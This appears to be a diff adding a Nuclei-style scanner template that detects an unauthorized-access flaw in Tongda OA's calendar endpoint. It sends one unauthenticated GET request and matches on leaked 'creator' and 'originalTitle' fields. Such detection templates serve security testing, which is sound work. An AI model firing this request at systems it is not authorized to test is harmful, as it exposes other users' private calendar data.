@@ -1,0 +1,21 @@
+id: tongda-meeting-unauthorized-access
+info:
+    name: tongda-meeting-unauthorized-access
+    author: xlens
+    severity: medium
+    reference:
+        - https://mp.weixin.qq.com/s/3bI7v-hv4rMUnCIT0GLkJA
+    tags: xlens-seed,tongda-meeting-unauthorized-access
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/general/calendar/arrange/get_cal_list.php?starttime=1548058874&endtime=33165447106&view=agendaDay'
+      headers:
+        Accept-Encoding: deflate
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/62.0.3202.9 Safari/537.36
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - status_code == 200 && contains(content_type, "json") && contains(body, to_string(to_string("creator"))) && contains(body, to_string(to_string("originalTitle")))
